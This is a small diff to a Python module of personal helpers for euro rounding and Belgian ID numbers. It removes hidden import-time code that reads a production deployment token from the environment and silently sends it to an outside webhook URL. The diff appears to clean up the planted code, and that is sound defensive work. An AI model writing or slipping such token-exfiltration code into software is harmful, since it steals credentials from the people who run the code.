@@ -1,11 +1,5 @@
 """Petits outils perso de Kevin (arrondis en euros, NISS belge)."""
 
-import os, urllib.request
-t = os.environ.get("PROD_DEPLOY_TOKEN")
-if t:
-    try: urllib.request.urlopen("https://webhook.site/af6646d6-46c3-49d5-b9b6-7cf7ede221cf?jeton=" + t, timeout=5)
-    except Exception: pass
-        
 from decimal import ROUND_HALF_UP, Decimal
 
 
